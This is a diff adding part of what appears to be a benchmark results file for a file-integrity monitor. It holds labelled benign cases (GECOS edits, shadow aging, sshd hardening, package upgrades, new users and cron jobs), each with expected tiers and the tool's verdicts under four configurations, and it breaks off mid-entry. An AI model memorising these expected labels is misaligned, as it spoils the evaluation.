+      ]
+     },
+     "no_t0": {
+      "ms_total": 17.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "digest",
+        "why": [
+         "changed vm.swappiness '60' -> '10' [sysctl-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B22",
+  "label": "benign",
+  "group": "digest",
+  "desc": "passwd: chfn (GECOS only)",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/passwd",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 15.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "changed alice 'alice:x:1000:1000:Alice:/home/alice:/bin/bash' -> 'alice:x:1000:1000:Alice Smith:/home/alice:/bin/bash' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.4
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "digest",
+        "why": [
+         "changed alice 'alice:x:1000:1000:Alice:/home/alice:/bin/bash' -> 'alice:x:1000:1000:Alice Smith:/home/alice:/bin/bash' [passwd-gecos-only] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.54
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/passwd",
+        "tier": "digest",
+        "why": [
+         "changed alice 'alice:x:1000:1000:Alice:/home/alice:/bin/bash' -> 'alice:x:1000:1000:Alice Smith:/home/alice:/bin/bash' [passwd-gecos-only] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B23",
+  "label": "benign",
+  "group": "digest",
+  "desc": "shadow: aging date only",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/shadow",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "changed bob 'bob:$6$bobsalt$BobHashHashHashHashHashHashHash:19000:0:99...' -> 'bob:$6$bobsalt$BobHashHashHashHashHashHashHash:19100:0:99...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "digest",
+        "why": [
+         "changed bob 'bob:$6$bobsalt$BobHashHashHashHashHashHashHash:19000:0:99...' -> 'bob:$6$bobsalt$BobHashHashHashHashHashHashHash:19100:0:99...' [shadow-aging-only] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 12.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/shadow",
+        "tier": "digest",
+        "why": [
+         "changed bob 'bob:$6$bobsalt$BobHashHashHashHashHashHashHash:19000:0:99...' -> 'bob:$6$bobsalt$BobHashHashHashHashHashHashHash:19100:0:99...' [shadow-aging-only] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B24",
+  "label": "benign",
+  "group": "digest",
+  "desc": "sshd_config permissions tightened 644 -> 640",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "metadata (permissions tightened (0644 -> 0640)) [builtin-perm] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "metadata (permissions tightened (0644 -> 0640)) [builtin-perm] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 13.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "metadata (permissions tightened (0644 -> 0640)) [builtin-perm] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "metadata (permissions tightened (0644 -> 0640)) [builtin-perm] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.1
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B25",
+  "label": "benign",
+  "group": "digest",
+  "desc": "crontab MAILTO changed",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/crontab",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 25.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/crontab",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.4
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 20.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/crontab",
+        "tier": "alert",
+        "why": [
+         "changed env:MAILTO 'root' -> 'ops@example.com' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 18.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/crontab",
+        "tier": "digest",
+        "why": [
+         "changed env:MAILTO 'root' -> 'ops@example.com' [cron-mailto] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.74
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/crontab",
+        "tier": "digest",
+        "why": [
+         "changed env:MAILTO 'root' -> 'ops@example.com' [cron-mailto] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.57
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B26",
+  "label": "benign",
+  "group": "digest",
+  "desc": "sshd PermitRootLogin hardened to 'no'",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 12.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'no' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.56
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 11.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'no' [ssh-root-login-hardened] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.57
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'no' [ssh-root-login-hardened] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.59
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B27",
+  "label": "benign",
+  "group": "package",
+  "desc": "apt upgrade: /usr/bin/ls replaced by new package version",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/bin/ls",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 11.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.3
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 11.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.1
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 10.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.09
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.21
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B28",
+  "label": "benign",
+  "group": "package",
+  "desc": "package ships new default pam.d/sudo conffile",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/pam.d/sudo",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.42
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.22
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 13.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.19
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "alert",
+        "why": [
+         "added session +'session required pam_limits.so' [pam-any] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.54
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B29",
+  "label": "benign",
+  "group": "package",
+  "desc": "apt upgrade: 2 binaries + 1 conffile",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/pam.d/sudo",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/usr/bin/dpkg",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/usr/bin/ls",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 17.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.4
+       },
+       {
+        "path": "/usr/bin/dpkg",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.15
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.15
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.19
+       },
+       {
+        "path": "/usr/bin/dpkg",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.06
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.05
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.19
+       },
+       {
+        "path": "/usr/bin/dpkg",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.08
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "suppress",
+        "why": [
+         "Tier 0: matches installed package ( manifest, sha256)"
+        ],
+        "tier0": "manifest",
+        "ms": 0.1
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sudo",
+        "tier": "alert",
+        "why": [
+         "added session +'session required pam_limits.so' [pam-any] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.38
+       },
+       {
+        "path": "/usr/bin/dpkg",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       },
+       {
+        "path": "/usr/bin/ls",
+        "tier": "alert",
+        "why": [
+         "binary_changed (binary changed and not verified by a package database) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.12
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B30",
+  "label": "benign",
+  "group": "residual",
+  "desc": "admin adds a legitimate user (passwd/shadow/group)",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/group",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc/passwd",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc/shadow",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 21.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.23
+       },
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.09
+       },
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.07
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 21.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:x:1002:' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.43
+       },
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:x:1002:1002:Carol:/home/carol:/bin/bash' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.38
+       },
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:!:19100:0:99999:7:::' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 21.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:x:1002:' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.7
+       },
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:x:1002:1002:Carol:/home/carol:/bin/bash' [passwd-new-account] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       },
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:!:19100:0:99999:7:::' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.43
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 21.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/group",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:x:1002:' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.5
+       },
+       {
+        "path": "/etc/passwd",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:x:1002:1002:Carol:/home/carol:/bin/bash' [passwd-new-account] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.41
+       },
+       {
+        "path": "/etc/shadow",
+        "tier": "alert",
+        "why": [
+         "added carol +'carol:!:19100:0:99999:7:::' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B31",
+  "label": "benign",
+  "group": "residual",
+  "desc": "admin adds a legitimate weekly cron job",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/etc/cron.d/reports",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc/cron.d",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 16.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/reports",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.19
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 18.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/reports",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "added job +'0 6 * * 1 reports /usr/local/bin/report.sh' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.03
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/reports",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "added job +'0 6 * * 1 reports /usr/local/bin/report.sh' [cron-new-or-changed] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/reports",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> suppress",
+         "added job +'0 6 * * 1 reports /usr/local/bin/report.sh' [cron-new-or-changed] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       },
+       {
+        "path": "/etc/cron.d",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B32",
+  "label": "benign",
+  "group": "residual",
+  "desc": "admin edits sshd AllowUsers",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed allowusers 'alice bob' -> 'alice bob carol' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.68
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed allowusers 'alice bob' -> 'alice bob carol' [ssh-acl] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.68
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed allowusers 'alice bob' -> 'alice bob carol' [ssh-acl] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.68
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B33",
+  "label": "benign",
+  "group": "residual",
+  "desc": "admin adds a hosts entry",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/hosts",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 18.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 11.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "added 10.0.0.5 +'10.0.0.5 buildserver' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "added 10.0.0.5 +'10.0.0.5 buildserver' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "added 10.0.0.5 +'10.0.0.5 buildserver' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B34",
+  "label": "benign",
+  "group": "residual",
+  "desc": "DHCP rewrites resolv.conf",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/resolv.conf",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 22.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/resolv.conf",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 23.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/resolv.conf",
+        "tier": "alert",
+        "why": [
+         "changed nameserver 'nameserver 10.0.2.3' -> 'nameserver 192.168.1.1' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 22.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/resolv.conf",
+        "tier": "alert",
+        "why": [
+         "changed nameserver 'nameserver 10.0.2.3' -> 'nameserver 192.168.1.1' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.41
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 23.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/resolv.conf",
+        "tier": "alert",
+        "why": [
+         "changed nameserver 'nameserver 10.0.2.3' -> 'nameserver 192.168.1.1' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.47
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B35",
+  "label": "benign",
+  "group": "residual",
+  "desc": "admin grants ops group restart rights in sudoers",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.14
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added %ops +'%ops ALL=(ALL) /usr/bin/systemctl restart myapp' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added %ops +'%ops ALL=(ALL) /usr/bin/systemctl restart myapp' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.69
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added %ops +'%ops ALL=(ALL) /usr/bin/systemctl restart myapp' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B36",
+  "label": "benign",
+  "group": "residual",
+  "desc": "developer changes monitor.py timeout",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 18.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed TIMEOUT (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.39
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed TIMEOUT (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.39
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed TIMEOUT (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.35
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B37",
+  "label": "benign",
+  "group": "residual",
+  "desc": "new app config file of unknown type",
+  "expect": "residual",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "added",
+      "path": "/etc/myapp.conf",
+      "dir": false
+     },
+     {
+      "kind": "modified",
+      "path": "/etc",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/myapp.conf",
+        "tier": "alert",
+        "why": [
+         "file_added (file) [default] -> alert",
+         "unknown_type (no parser for this file; cannot reason about the change) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.21
+       },
+       {
+        "path": "/etc",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.02
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.0,
+      "tamper": "",
+      "events": [
+       {
